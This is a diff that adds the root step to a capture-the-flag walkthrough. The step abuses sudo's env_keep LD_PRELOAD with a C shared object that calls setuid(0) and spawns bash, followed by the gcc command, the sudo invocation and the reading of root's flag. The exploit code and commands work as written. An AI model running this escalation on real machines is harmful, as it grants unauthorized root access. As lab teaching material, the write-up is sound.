@@ -170,8 +170,59 @@ LDPRELOAD:-
   Ld preload vulnerability exist when give Ld preload variable malicious program and this led to be root. 
   Note that Ld preload when running it running as root user. 
 
+Check for LD_PRELOAD (with the env_keep option)
 
-now we need to run script with c programming language 
+![road19](https://user-images.githubusercontent.com/101402676/236411323-7389dffb-54d6-443d-953f-33323e28788a.png)
+
+
+now we need to run script with c programming language. we need this script to spawn bash shell script (this is malicious script)
+open nano with extention c and write :-
+
+#include <stdio.h>
+#include <sys/types.h>
+#include <stdlib.h>
+void _init() {
+ unsetenv("LD_PRELOAD");
+ setgid(0);
+ setuid(0);
+ system("/bin/bash");
+}
+
+
+
+
+
+![road20](https://user-images.githubusercontent.com/101402676/236412041-acf3d99a-cefa-41ae-b20b-dbe3f8c0456f.png)
+
+
+
+save the script and compile with gcc, write :-
+gcc -fPIC -shared -o shell.so exploit.c -nostartfiles
+
+![road21](https://user-images.githubusercontent.com/101402676/236412643-5d4686a9-26e6-4856-82ca-deca03c57772.png)
+
+
+
+now we run ldpreload as root, write :-
+sudo LD_PRELOAD=/tmp/shell.so sky_backup_utility
+
+![road22](https://user-images.githubusercontent.com/101402676/236413226-f016e6a4-f8b5-44c8-af4c-749c2fe9e8c3.png)
+
+
+now we are root !!!
+
+open the root flag by write :-
+
+cat /root/root.txt
+
+![road23](https://user-images.githubusercontent.com/101402676/236413570-47d723f2-2f98-47ea-af74-2ea645295932.png)
+
+
+
+now we get the two flags!!!
+
+
+Thankyou......
 
 
 
